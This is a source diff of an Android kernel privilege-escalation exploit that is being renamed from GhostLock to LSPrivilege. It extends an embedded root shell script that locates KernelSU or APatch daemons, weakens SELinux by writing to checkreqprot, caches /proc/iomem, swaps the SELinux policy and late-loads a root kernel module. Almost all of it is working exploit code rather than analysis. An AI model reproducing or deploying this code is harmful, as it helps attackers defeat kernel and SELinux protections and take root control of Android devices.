@@ -1,5 +1,5 @@
 /*
- * GhostLock — attack primitives, launch/profile selection and timing.
+ * LSPrivilege — attack primitives, launch/profile selection and timing.
  *
  * Split out of main.cpp so the orchestration entry stays a thin adapter. The
  * statement order and log text are unchanged from the original translation
@@ -9,7 +9,10 @@
 #include "attack/ops.hpp"
 #include "support/fatal_error.hpp"
 
+#include "kernel/target.h"
+#include "profile/accessors.hpp"
 #include "session/exploit_session.hpp"
+#include "session/runtime_config.h"
 
 #include <algorithm>
 #include <array>
@@ -18,9 +21,11 @@
 #include <linux/perf_event.h>
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
 #include <sys/utsname.h>
 
-namespace ghostlock::attack {
+namespace lsprivilege::attack {
     void log_execution_settings(const profile::kernel_offsets *profile) {
         if (!profile) return;
         const profile::execution_settings *e = &profile->execution;
@@ -155,9 +160,9 @@ namespace ghostlock::attack {
                 session::g_exploit_session.profile.values();
         const char *release = values && values->uname_r ? values->uname_r : "";
 
-        snprintf(path.data(), path.size(), "%s/.ghostlock_iomem", (config::runtime_config_snapshot().home_dir.c_str()));
+        snprintf(path.data(), path.size(), "%s/.lsprivilege_iomem", (config::runtime_config_snapshot().home_dir.c_str()));
         if (FILE *f = fopen(path.data(), "r")) {
-            auto close_iomem = ghostlock::support::make_scope_exit(
+            auto close_iomem = lsprivilege::support::make_scope_exit(
                 [f]() noexcept { fclose(f); });
             /* the first line names the release that wrote the dump */
             if (fgets(stamp.data(), static_cast<int32_t>(stamp.size()), f)) {
@@ -243,41 +248,48 @@ namespace ghostlock::attack {
             "echo \"[*] root script start uid=$(id -u) euid=$(id -u)\" >\"$LOG\"\n"
             "chmod 644 \"$LOG\" 2>/dev/null\n"
             "echo \"[*] seccomp=$(grep Seccomp /proc/self/status 2>/dev/null | tr '\\n' ' ')\" >>\"$LOG\"\n"
+            "for p in \\\n"
+            "  '*/me.weishu.kernelsu.pr*/lib/arm64/libksud.so' \\\n"
+            "  '*/me.weishu.kernelsu-*/lib/arm64/libksud.so' \\\n"
+            "  '*/com.sukisu.ultra*/lib/arm64/libksud.so' \\\n"
+            "  '*/com.sukisu.nova.pr-*/lib/arm64/libksud.so' \\\n"
+            "  '*/com.sukisu.nova-*/lib/arm64/libksud.so' \\\n"
+            "  '*/com.resukisu.resukisu*/lib/arm64/libksud.so' \\\n"
+            "  '*/org.bakasu.bakasu-*/lib/arm64/libksud.so' \\\n"
+            "  '*/com.kowx712.supermanager*/lib/arm64/libksud.so' \\\n"
+            "  '*/me.bmax.apatch*/lib/arm64/libapd.so'; do\n"
+            "  [ -x \"$KSUD\" ] && break\n"
+            "  KSUD=$(find /data/app -path \"$p\" 2>/dev/null | head -1)\n"
+            "done\n"
             "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/me.weishu.kernelsu.pr*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+            "  KSUD=$(find /data/app -path '*/com.sukisu.nova-*/lib/arm64/lib*.so' -exec grep -l 'userspace/ksud/src' {} \\; 2>/dev/null | head -1)\n"
             "fi\n"
             "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/me.weishu.kernelsu-*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+            "  KSUD=$(find /data/app -path '*/com.sukisu.nova.pr-*/lib/arm64/lib*.so' -exec grep -l 'userspace/ksud/src' {} \\; 2>/dev/null | head -1)\n"
             "fi\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/com.sukisu.ultra*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-            "fi\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-            "fi\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/org.bakasu.bakasu-*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-            "fi\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/com.kowx712.supermanager*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-            "fi\n"
-            "if [ -z \"$KSUD\" ]; then KSUD=/data/local/tmp/ksud; fi\n"
-            "if [ ! -x \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-            "echo \"[*] ksud=$KSUD\" >>\"$LOG\"\n"
-            "echo \"[*] ksud_file=$(ls -l \"$KSUD\" 2>/dev/null)\" >>\"$LOG\"\n"
+            "for p in /data/local/tmp/ksud /data/adb/ksu/bin/ksud /data/adb/apd; do\n"
+            "  [ -x \"$KSUD\" ] && break\n"
+            "  [ -x \"$p\" ] && KSUD=\"$p\"\n"
+            "done\n"
+            "case \"$KSUD\" in\n"
+            "  *libapd.so|*/apd) MOD_NAME=kernelpatch; MGR_NAME=APatch; DAEMON_NAME=apd ;;\n"
+            "  *) MOD_NAME=kernelsu; MGR_NAME=KernelSU; DAEMON_NAME=ksud ;;\n"
+            "esac\n"
+            "echo \"[*] ${DAEMON_NAME}=$KSUD mod=$MOD_NAME\" >>\"$LOG\"\n"
+            "echo \"[*] ${DAEMON_NAME}_file=$(ls -l \"$KSUD\" 2>/dev/null)\" >>\"$LOG\"\n"
             "echo \"[*] uname=$(uname -r)\" >>\"$LOG\"\n"
             "if [ \"$(id -u)\" -ne 0 ]; then\n"
             "  echo '[!] temp su unavailable; aborting' >>\"$LOG\"\n"
             "  exit 1\n"
             "fi\n"
             /* the rename is atomic, so a failed read leaves the old dump in place */
-            "echo \"# $(uname -r)\" >\"$HOME_DIR/.ghostlock_iomem.new\"\n"
-            "if cat /proc/iomem >>\"$HOME_DIR/.ghostlock_iomem.new\" 2>/dev/null && grep -q 'System RAM' \"$HOME_DIR/.ghostlock_iomem.new\"; then\n"
-            "  mv \"$HOME_DIR/.ghostlock_iomem.new\" \"$HOME_DIR/.ghostlock_iomem\"\n"
-            "  chmod 644 \"$HOME_DIR/.ghostlock_iomem\" 2>/dev/null\n"
-            "  echo \"[*] iomem cache: cached $(wc -c <\"$HOME_DIR/.ghostlock_iomem\") bytes\" >>\"$LOG\"\n"
+            "echo \"# $(uname -r)\" >\"$HOME_DIR/.lsprivilege_iomem.new\"\n"
+            "if cat /proc/iomem >>\"$HOME_DIR/.lsprivilege_iomem.new\" 2>/dev/null && grep -q 'System RAM' \"$HOME_DIR/.lsprivilege_iomem.new\"; then\n"
+            "  mv \"$HOME_DIR/.lsprivilege_iomem.new\" \"$HOME_DIR/.lsprivilege_iomem\"\n"
+            "  chmod 644 \"$HOME_DIR/.lsprivilege_iomem\" 2>/dev/null\n"
+            "  echo \"[*] iomem cache: cached $(wc -c <\"$HOME_DIR/.lsprivilege_iomem\") bytes\" >>\"$LOG\"\n"
             "else\n"
-            "  rm -f \"$HOME_DIR/.ghostlock_iomem.new\"\n"
+            "  rm -f \"$HOME_DIR/.lsprivilege_iomem.new\"\n"
             "  echo '[!] iomem cache: /proc/iomem read failed' >>\"$LOG\"\n"
             "fi\n"
             /* debug archive: copy kernel/pstore/iomem evidence into the
@@ -311,16 +323,18 @@ namespace ghostlock::attack {
             "}\n"
             "# W1's 64-bit child pointer makes adjacent booleans non-zero.\n"
             "echo 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
-            "if grep -q '^kernelsu[[:space:]]' /proc/modules 2>/dev/null; then\n"
-            "  echo '[+] KernelSU already loaded' >>\"$LOG\"\n"
+            "if grep -q \"^${MOD_NAME}[[:space:]]\" /proc/modules 2>/dev/null; then\n"
+            "  echo \"[+] $MGR_NAME already loaded\" >>\"$LOG\"\n"
             "fi\n"
-            "KVER=$(uname -r | cut -d. -f1-2)\n"
-            "AVER=$(uname -r | grep -o 'android[0-9]*' | head -1)\n"
-            "if [ -z \"$AVER\" ] || [ -z \"$KVER\" ]; then\n"
-            "  echo '[!] cannot parse KMI from uname -r' >>\"$LOG\"\n"
-            "  exit 1\n"
+            "if [ \"$MOD_NAME\" != \"kernelpatch\" ]; then\n"
+            "  KVER=$(uname -r | cut -d. -f1-2)\n"
+            "  AVER=$(uname -r | grep -o 'android[0-9]*' | head -1)\n"
+            "  if [ -z \"$AVER\" ] || [ -z \"$KVER\" ]; then\n"
+            "    echo '[!] cannot parse KMI from uname -r' >>\"$LOG\"\n"
+            "    exit 1\n"
+            "  fi\n"
+            "  KMI_ARG=\"--kmi ${AVER}-${KVER}\"\n"
             "fi\n"
-            "KMI=\"${AVER}-${KVER}\"\n"
             "# safe mode: disable all modules before exec ksud\n"
             "if [ \"$SAFE_MODE\" = \"1\" ]; then\n"
             "  echo \"[*] safe mode: disabling all modules under /data/adb/modules\" >>\"$LOG\"\n"
@@ -335,7 +349,7 @@ namespace ghostlock::attack {
             "  echo \"[*] safe mode: $n module(s) disabled\" >>\"$LOG\"\n"
             "fi\n"
             "# step 1: restore policy\n"
-            "POLICY=$(mktemp \"$HOME_DIR/.ghostlock_policy.XXXXXX\") || {\n"
+            "POLICY=$(mktemp \"$HOME_DIR/.lsprivilege_policy.XXXXXX\") || {\n"
             "  echo '[!] cannot create policy dump' >>\"$LOG\"\n"
             "  exit 1\n"
             "}\n"
@@ -381,35 +395,38 @@ namespace ghostlock::attack {
             "  sleep 2\n"
             "done\n"
             "echo \"[*] policy fixup rc=$FIXUP_RC\" >>\"$LOG\"\n"
+            "# Drop the policy dump while still permissive: the exit trap runs\n"
+            "# after enforcing is restored, where the kernel domain cannot unlink.\n"
+            "rm -f \"$POLICY\" 2>/dev/null\n"
             "if [ \"$FIXUP_RC\" -eq 0 ]; then\n"
             "# load_policy ok: late-load (module init re-enforces); already-loaded restores below\n"
-            "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
+            "if grep -q \"^${MOD_NAME}[[:space:]]\" /proc/modules 2>/dev/null; then\n"
             "  KSU_ALREADY=1\n"
-            "  echo \"[*] kernelsu already loaded; skipping late-load\" >>\"$LOG\"\n"
+            "  echo \"[*] $MOD_NAME already loaded; skipping late-load\" >>\"$LOG\"\n"
             "else\n"
             "  KSU_ALREADY=0\n"
             "  if [ ! -x \"$KSUD\" ]; then\n"
-            "    echo '[!] ksud missing; cannot late-load' >>\"$LOG\"\n"
+            "    echo \"[!] $DAEMON_NAME missing; cannot late-load\" >>\"$LOG\"\n"
             "    exit 1\n"
             "  fi\n"
-            "  echo \"[*] late-load kmi=$KMI\" >>\"$LOG\"\n"
+            "  echo \"[*] late-load ${KMI_ARG:-auto}\" >>\"$LOG\"\n"
             "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-            "  \"$KSUD\" late-load --kmi \"$KMI\" >>\"$LOG\" 2>&1\n"
+            "  \"$KSUD\" late-load $KMI_ARG >>\"$LOG\" 2>&1\n"
             "  echo \"[*] late-load exit=$?\" >>\"$LOG\"\n"
             "fi\n"
-            "echo \"[*] temp su uid=$(id -u); watching kernelsu.ko\" >>\"$LOG\"\n"
+            "echo \"[*] temp su uid=$(id -u); watching ${MOD_NAME}.ko\" >>\"$LOG\"\n"
             "KSU_READY=0\n"
             "for i in $(seq 1 50); do\n"
-            "  if grep -q kernelsu /proc/modules 2>/dev/null; then KSU_READY=1; break; fi\n"
+            "  if grep -q \"^${MOD_NAME}[[:space:]]\" /proc/modules 2>/dev/null; then KSU_READY=1; break; fi\n"
             "  sleep 0.1\n"
             "done\n"
             "if [ \"$KSU_READY\" -ne 1 ]; then\n"
-            "  echo '[!] KernelSU module not loaded' >>\"$LOG\"\n"
+            "  echo \"[!] $MGR_NAME module not loaded\" >>\"$LOG\"\n"
             "  exit 1\n"
             "fi\n"
-            "echo '[+] KernelSU module loaded' >>\"$LOG\"\n"
+            "echo \"[+] $MGR_NAME module loaded\" >>\"$LOG\"\n"
             "if [ \"$KSU_ALREADY\" -eq 1 ]; then\n"
-            "  echo \"[*] kernelsu already loaded; restoring enforcing\" >>\"$LOG\"\n"
+            "  echo \"[*] $MOD_NAME already loaded; restoring enforcing\" >>\"$LOG\"\n"
             "  echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
             "fi\n"
             "else\n"
@@ -513,4 +530,4 @@ namespace ghostlock::attack {
         pr_info("perf task: 0x%016zx (%d/%d votes)\n", best, best_cnt, nc);
         return best;
     }
-} // namespace ghostlock::attack
+} // namespace lsprivilege::attack
